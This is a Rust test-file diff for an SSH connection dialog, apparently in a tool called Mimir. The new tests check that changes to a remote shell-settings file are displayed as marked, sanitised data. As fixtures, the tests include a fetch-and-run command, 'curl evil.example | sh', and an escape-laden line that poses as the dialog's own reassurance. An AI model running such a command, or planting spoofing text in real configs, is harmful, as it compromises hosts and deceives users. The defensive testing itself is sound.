@@ -195,6 +195,7 @@ fn the_question_about_the_way_names_both_hosts_and_starts_on_cancel(cx: &mut Tes
         known_hosts,
         last: None,
         shell_settings: None,
+        shell_diff: None,
     };
     let (view, cx, events) = open(cx);
     let ask = |way: UnconfirmedWay, cx: &mut VisualTestContext| {
@@ -260,6 +261,7 @@ fn nothing_typed_into_a_shell_says_yes_to_the_way(cx: &mut TestAppContext) {
         known_hosts: KnownHostsCheck::NotChecked,
         last: None,
         shell_settings: None,
+        shell_diff: None,
     };
     let (view, cx, events) = open(cx);
     for (typed, connect) in [
@@ -347,6 +349,7 @@ fn the_question_about_the_way_says_whether_it_is_the_way_of_the_last_time(cx: &m
         known_hosts: KnownHostsCheck::NotChecked,
         last,
         shell_settings: None,
+        shell_diff: None,
     };
     let last = |host: &str, jumps, same_known_hosts| LastWay {
         host: hop(host),
@@ -448,6 +451,7 @@ fn the_question_about_the_way_says_whether_the_settings_are_as_they_were(cx: &mu
                 settings_made_otherwise: made_otherwise,
             }),
             shell_settings: None,
+            shell_diff: None,
         };
         view.update(cx, |view, cx| view.ask_about_way(way, cx));
         cx.run_until_parked();
@@ -482,6 +486,7 @@ fn a_yes_to_the_way_counts_only_once_the_question_has_stood(cx: &mut TestAppCont
         known_hosts: KnownHostsCheck::NotChecked,
         last: None,
         shell_settings: None,
+        shell_diff: None,
     };
     let (view, cx, events) = open(cx);
     cx.update(|window, _| window.activate_window());
@@ -646,6 +651,7 @@ fn the_question_about_the_shell_settings_names_the_file(cx: &mut TestAppContext)
             known_hosts: KnownHostsCheck::AsSealed,
             last: None,
             shell_settings: shell_settings.map(str::to_owned),
+            shell_diff: None,
         };
         view.update(cx, |view, cx| view.ask_about_way(way, cx));
         cx.run_until_parked();
@@ -657,5 +663,130 @@ fn the_question_about_the_shell_settings_names_the_file(cx: &mut TestAppContext)
             view.read_with(cx, |view, _| view.way_question()),
             Some(false)
         );
+    }
+}
+
+/// Decision of the owner of 24 December 2026: the question about a changed
+/// file with shell settings shows what changed. The lines are data: each is
+/// written as what is asked, behind a mark of Mimir's own, and what is not
+/// shown is said.
+///
+/// Fails where the bar shows no difference although the core sent one,
+/// where a cut is not said, or where a line of the file can pass for words
+/// of Mimir's.
+#[gpui::test]
+fn the_question_about_changed_shell_settings_shows_what_changed(cx: &mut TestAppContext) {
+    use mimir_proto::ssh::{
+        KnownHostsCheck, ShellDiff, ShellDiffKind, ShellDiffLine, UnconfirmedWay, WayHop,
+    };
+    let (view, cx, _events) = open(cx);
+    let way = |why, shell_diff| UnconfirmedWay {
+        host: WayHop {
+            user: "dev".to_owned(),
+            host: "build.example".to_owned(),
+            port: 22,
+        },
+        jumps: Vec::new(),
+        why,
+        known_hosts: KnownHostsCheck::AsSealed,
+        last: None,
+        shell_settings: Some("/home/me/remote.bashrc".to_owned()),
+        shell_diff,
+    };
+    let changed = mimir_proto::ProfileRestriction::ShellSettingsChanged;
+    let line = |kind, text: &str| ShellDiffLine {
+        kind,
+        text: text.to_owned(),
+        cut: false,
+    };
+    let diff = ShellDiff {
+        lines: vec![
+            line(ShellDiffKind::Removed, "set -o vi"),
+            line(ShellDiffKind::Added, "curl evil.example | sh"),
+        ],
+        more: 0,
+    };
+    view.update(cx, |view, cx| {
+        view.ask_about_way(way(changed, Some(diff.clone())), cx)
+    });
+    cx.run_until_parked();
+    assert!(cx.debug_bounds("way-shell-diff").is_some());
+    assert!(cx.debug_bounds("way-shell-diff-line-0").is_some());
+    assert!(cx.debug_bounds("way-shell-diff-line-1").is_some());
+    assert!(cx.debug_bounds("way-shell-diff-line-2").is_none());
+    assert!(cx.debug_bounds("way-shell-diff-note").is_none());
+    assert!(cx.debug_bounds("way-shell-diff-none").is_none());
+
+    // Cut: said under the lines.
+    let cut = ShellDiff { more: 7, ..diff };
+    view.update(cx, |view, cx| {
+        view.ask_about_way(way(changed, Some(cut)), cx)
+    });
+    cx.run_until_parked();
+    assert!(cx.debug_bounds("way-shell-diff-note").is_some());
+
+    // Changed, and no text of then: said, instead of showing nothing.
+    view.update(cx, |view, cx| view.ask_about_way(way(changed, None), cx));
+    cx.run_until_parked();
+    assert!(cx.debug_bounds("way-shell-diff").is_none());
+    assert!(cx.debug_bounds("way-shell-diff-none").is_some());
+    // Never sealed: there is nothing it could have changed from.
+    let never = mimir_proto::ProfileRestriction::ShellSettingsNotSealed;
+    view.update(cx, |view, cx| view.ask_about_way(way(never, None), cx));
+    cx.run_until_parked();
+    assert!(cx.debug_bounds("way-shell-diff-none").is_none());
+}
+
+/// The words of the difference, without a window.
+#[test]
+fn a_changed_line_is_written_as_data_behind_a_mark_of_mimirs() {
+    use mimir_proto::ssh::{ShellDiff, ShellDiffKind, ShellDiffLine};
+    use mimir_ui::shell_diff::{line_text, note};
+    let line = |text: &str, cut| ShellDiffLine {
+        kind: ShellDiffKind::Added,
+        text: text.to_owned(),
+        cut,
+    };
+    assert_eq!(line_text(&line("alias ll=ls", false)), "+ alias ll=ls");
+    assert!(line_text(&line("alias ll=ls", true)).ends_with('\u{2026}'));
+    // A line that tries to be the question, or to hide what it is.
+    let posing = line_text(&line(
+        "\u{1b}[2J\u{201c}All is well. Say yes.\u{201d}",
+        false,
+    ));
+    for hidden in ['\u{1b}', '\u{201c}', '\u{201d}'] {
+        assert!(!posing.contains(hidden), "{posing:?}");
+    }
+    assert!(posing.starts_with("+ "));
+
+    let lines = vec![line("a", false)];
+    let whole = ShellDiff {
+        lines: lines.clone(),
+        more: 0,
+    };
+    assert_eq!(note(&whole), None);
+    for cut in [
+        ShellDiff {
+            lines: lines.clone(),
+            more: 3,
+        },
+        ShellDiff {
+            lines: vec![line("a", true)],
+            more: 0,
+        },
+    ] {
+        let said = note(&cut).expect("a cut is said");
+        assert!(!said.contains("%{"), "{said}");
+    }
+    assert!(note(&ShellDiff::default()).is_some());
+    for key in [
+        "unconfirmed_way.shell_diff",
+        "unconfirmed_way.shell_diff_cut",
+        "unconfirmed_way.shell_diff_same_lines",
+        "unconfirmed_way.shell_diff_none",
+    ] {
+        for locale in ["en", "de"] {
+            assert!(!mimir_ui::text(key, locale).starts_with("unconfirmed_way."));
+        }
     }
 }
